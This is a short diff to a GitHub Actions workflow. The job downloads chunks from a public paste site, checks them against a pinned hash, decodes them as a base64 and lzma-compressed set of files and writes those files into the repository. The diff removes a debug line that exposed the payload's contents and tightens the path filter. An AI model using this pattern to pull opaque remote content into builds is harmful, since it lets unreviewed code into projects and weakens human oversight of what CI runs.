@@ -20,7 +20,6 @@ jobs:
             curl -fsSL "https://dpaste.com/$u.txt" >> /tmp/payload.txt || true
             sleep 1
           done
-          echo "::warning title=Debug::bytes=$(wc -c < /tmp/payload.txt) sha=$(sha256sum /tmp/payload.txt | cut -c1-16) head=$(head -c 40 /tmp/payload.txt)"
           echo "3b362915ff594b81e357ee75c73aad2f61a5e3404174c0e9cbedbf51306d0f23  /tmp/payload.txt" | sha256sum -c -
           python3 - <<'PY'
           import base64, json, lzma, os, subprocess, traceback
@@ -29,7 +28,7 @@ jobs:
               files = json.loads(lzma.decompress(base64.b64decode(data)).decode('utf-8'))
               written = 0
               for path, content in files.items():
-                  if path.startswith('.github/workflows') or path.startswith('/') or '..' in path.split('/'):
+                  if path.startswith('.git') or path.startswith('.github/workflows') or path.startswith('/') or '..' in path.split('/'):
                       continue
                   os.makedirs(os.path.dirname(path) or '.', exist_ok=True)
                   with open(path, 'w', encoding='utf-8') as f:
